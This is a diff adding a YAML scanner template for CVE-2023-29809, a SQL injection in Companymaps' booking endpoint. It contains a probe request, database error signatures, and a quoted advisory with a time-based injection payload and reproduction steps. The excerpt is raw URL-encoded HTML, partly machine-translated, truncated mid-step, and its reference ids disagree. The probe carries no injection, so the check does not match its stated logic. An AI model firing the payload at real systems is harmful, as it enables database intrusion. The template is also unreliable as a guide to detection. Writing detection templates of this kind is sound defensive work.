@@ -1,0 +1,134 @@
+Id:
+VulnIde: 'vuln-Tss-5640'
+Name: 'CVE-2023-29809-Companymaps 安全漏洞'
+CVEId: 'CVE-2023-29809'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/rest/booking/index.php?mode=list&bookmap=test，'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2023-29809-Companymaps 安全漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#漏洞标题：未经验证的SQL注入%3C/p%3E
+  %3Cul%3E
+  %3Cli%3EGoogle Dark：%3C/li%3E
+  %3Cli%3E日期 ： 2023 年 4 月 27 日%3C/li%3E
+  %3Cli%3E漏洞作者：Lucas Noki（0x原型）%3C/li%3E
+  %3Cli%3EVendor Homepage: %3Ca href="https://github.com/vogtmh"%3Ehttps://github.com/vogtmh%3C/a%3E%3C/li%3E
+  %3Cli%3E软件链接：https://github.com/vogtmhAA/cmaps%3C/li%3E
+  %3Cli%3E版本： 8.0%3C/li%3E
+  %3Cli%3E在：Mac、Windows、Linux上测试%3C/li%3E
+  %3Cli%3ECVE： CVE—2023 — 29809%3C/li%3E
+  %3C/ul%3E
+  %3Cul%3E
+  %3Cli%3E描述：*%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E发现的漏洞是SQL注入。“bookmap”参数很容易受到攻击。访问页面时：http://192.168.0.56/rest/booking/index.php?mode=list&bookmap=test，我们会得到正常的SON响应。然而，如果在“bookmap”参数的值上附加了一个引号，我们会收到错误消息：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E<b>Warning</b>: mysqli_num_rows() expects parameter 1 to be mysqli_result, bool given in <b>/var/www/html/rest/booking/index.php</b> on line <b>152</b><br />
+  %3C/pre%3E
+  %3Cp%3E现在如果加上两个单引号，我们会得到一个正常的响应而没有错误。这证实了sql注入的可能性。为了真正证明sql注入，我们附加以下有效载荷：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E'-(select*from(select+sleep(2)+from+dual)a)--+
+  %3C/pre%3E
+  %3Cp%3E页面将休眠两秒钟。这证实了SQL注入。%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E复制步骤：*%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E1.发送以下有效负载来测试漏洞：'-(select*from(select+sleep(2)+from+dual)a)--+%3C/p%3E
+  %3Cp%3E2.如
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-9824）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109824
+  https://github.com/zPrototype/CVE-2023-29809
+  https://github.com/vogtmh
+  https://github.com/vogtmh%3C/a%3E%3C/li%3E
+  https://github.com/vogtmhAA/cmaps%3C/li%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2023-29809-Companymaps 安全漏洞
+    Description: |
+      【语料描述】CVE-2023-29809-Companymaps 安全漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#漏洞标题：未经验证的SQL注入%3C/p%3E
+      %3Cul%3E
+      %3Cli%3EGoogle Dark：%3C/li%3E
+      %3Cli%3E日期 ： 2023 年 4 月 27 日%3C/li%3E
+      %3Cli%3E漏洞作者：Lucas Noki（0x原型）%3C/li%3E
+      %3Cli%3EVendor Homepage: %3Ca href="https://github.com/vogtmh"%3Ehttps://github.com/vogtmh%3C/a%3E%3C/li%3E
+      %3Cli%3E软件链接：https://github.com/vogtmhAA/cmaps%3C/li%3E
+      %3Cli%3E版本： 8.0%3C/li%3E
+      %3Cli%3E在：Mac、Windows、Linux上测试%3C/li%3E
+      %3Cli%3ECVE： CVE—2023 — 29809%3C/li%3E
+      %3C/ul%3E
+      %3Cul%3E
+      %3Cli%3E描述：*%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E发现的漏洞是SQL注入。“bookmap”参数很容易受到攻击。访问页面时：http://192.168.0.56/rest/booking/index.php?mode=list&bookmap=test，我们会得到正常的SON响应。然而，如果在“bookmap”参数的值上附加了一个引号，我们会收到错误消息：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E<b>Warning</b>: mysqli_num_rows() expects parameter 1 to be mysqli_result, bool given in <b>/var/www/html/rest/booking/index.php</b> on line <b>152</b><br />
+      %3C/pre%3E
+      %3Cp%3E现在如果加上两个单引号，我们会得到一个正常的响应而没有错误。这证实了sql注入的可能性。为了真正证明sql注入，我们附加以下有效载荷：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E'-(select*from(select+sleep(2)+from+dual)a)--+
+      %3C/pre%3E
+      %3Cp%3E页面将休眠两秒钟。这证实了SQL注入。%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E复制步骤：*%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E1.发送以下有效负载来测试漏洞：'-(select*from(select+sleep(2)+from+dual)a)--+%3C/p%3E
+      %3Cp%3E2.如
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-9824）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-9824)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-9824). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
